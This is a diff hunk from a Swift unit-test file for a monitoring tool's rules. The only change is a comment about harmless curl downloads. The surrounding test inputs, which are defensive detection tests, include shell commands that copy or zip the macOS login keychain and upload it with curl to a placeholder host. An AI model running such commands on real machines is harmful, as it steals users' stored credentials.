@@ -267,7 +267,7 @@ final class WatchInstallerTests: XCTestCase {
         XCTAssertTrue(WatchRules.copiesKeychainFile(sh("cp ~/Library/Keychains/login.keychain-db /tmp/x && curl -F f=@/tmp/x https://x.example")))
         XCTAssertTrue(WatchRules.copiesKeychainFile(sh("/usr/bin/zip -r /tmp/k.zip /Users/me/Library/Keychains/login.keychain-db")))
         XCTAssertTrue(WatchRules.copiesKeychainFile(proc("cp", ["cp", "/Users/me/Library/Keychains/login.keychain-db", "/tmp/x"])))
-        // Reading an answer is not installing: these alerted on 15 Nov 2026.
+        // Reading an answer is not installing: the download is stored, printed or parsed, never run.
         for harmless in [#"code=$(curl -s -o /dev/null -w '%{http_code}' http://localhost:8787/); echo $code"#,
                          #"for u in a b; do s=$(curl -sI "https://x.example$u" | head -1); echo "$u $s"; done"#,
                          #"curl -s https://api.npmjs.org/downloads/point/last-week/x | python3 -c 'import json,sys; print(json.load(sys.stdin))'"#,
